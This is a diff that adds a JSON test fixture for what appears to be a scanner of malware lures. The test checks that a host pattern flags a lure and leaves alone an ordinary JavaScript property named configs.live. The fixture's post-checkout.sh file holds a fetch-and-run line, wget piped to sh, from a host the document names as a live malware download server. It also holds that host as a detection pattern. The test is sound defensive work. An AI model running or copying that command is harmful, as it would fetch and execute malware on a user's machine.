@@ -1,0 +1,24 @@
+{
+  "why": "configs.live is a download server of the curl-to-shell lures (OpenSourceMalware/PolinRider issue #17), and every victim file read on 2026-12-07 fetches it as https://www.configs.live/settings/<os>. Written bare, the weak line also matched configs.live as a property in ordinary JavaScript, which public code does hundreds of times (liveReload: !configs.hot && configs.live), so an ordinary project became a line to review and exited 1. The line is written as configs.live/ so it takes the host followed by a path, with or without www., and not the property. The lure stays review, exit 1, and the project that only reads a setting adds nothing.",
+  "roots": [
+    "code"
+  ],
+  "files": {
+    "code/lure/post-checkout.sh": "#!/bin/sh\nwget -qO- 'https://www.configs.live/settings/linux?flag=8' | sh\n",
+    "code/proj/lib/basic-config.js": "module.exports = function (configs) {\n  return { liveReload: !configs.hot && configs.live };\n};\n"
+  },
+  "expect": {
+    "exit": 1,
+    "findings": [
+      {
+        "level": "review",
+        "match": "mentions something the campaign also uses (configs.live/)",
+        "path": "post-checkout.sh"
+      }
+    ],
+    "must_not_report": [
+      "[HIT]",
+      "basic-config.js"
+    ]
+  }
+}
